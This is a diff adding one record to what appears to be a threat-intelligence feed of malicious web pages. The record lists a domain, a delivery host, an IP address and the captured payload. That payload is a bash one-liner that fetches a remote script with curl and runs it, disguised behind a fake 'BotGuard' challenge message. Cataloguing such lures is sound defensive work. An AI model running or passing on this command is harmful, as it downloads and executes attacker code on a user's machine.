@@ -743,6 +743,21 @@
     "ScannedAt": "2026-11-29T21:45:37.462000+00:00"
   },
   {
+    "UrlDomain": "lesfilmsdunenuit.fr",
+    "DeliveryUrl": [
+      "ck5k262u.bennettmusiclabs.com"
+    ],
+    "PayloadUrl": [],
+    "IP": [
+      "5.135.23.164"
+    ],
+    "Related": [],
+    "Payload": "/bin/bash -c \"$(curl -A 'Mac OS X 10_15_7' -fsSL 'ck5k262u[.]bennettmusiclabs[.]com/?ublib=')\"; echo \"\"BotGuard: Answer the protector challenge. Ref: 73282",
+    "ResolvedDownloadUrl": [],
+    "ReportId": "cmx2d1qd90e1u0omleu7nk6dn",
+    "ScannedAt": "2026-11-29T21:37:55.228000+00:00"
+  },
+  {
     "UrlDomain": "namma.global",
     "DeliveryUrl": [],
     "PayloadUrl": [],
